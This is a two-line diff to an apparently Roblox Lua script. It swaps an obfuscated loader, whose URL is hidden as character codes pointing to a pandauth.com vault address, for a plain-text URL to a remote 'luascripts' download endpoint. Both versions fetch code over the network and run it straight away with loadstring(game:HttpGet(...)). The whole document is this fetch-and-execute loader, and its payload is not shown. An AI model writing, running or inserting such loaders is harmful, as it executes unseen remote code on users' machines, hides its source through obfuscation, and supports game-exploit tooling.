@@ -1,1 +1,2 @@
-local _a=string.char(104,116,116,112,115,58,47,47,118,97,117,108,116,46,112,97,110,100,97,117,116,104,46,99,111,109,47,107,118,115,47,56,55,99,101,55,97,99,55,56,56,51,99,98,54,56,100)loadstring(game:HttpGet(_a))()
+local Url = "https://api.jnkie.com/api/v1/luascripts/public/e4a093650b5dd2a78c3652e94b986097b2f0d7388e0bfbea7ab6c9ab37e0998e/download"
+loadstring(game:HttpGet(Url))()
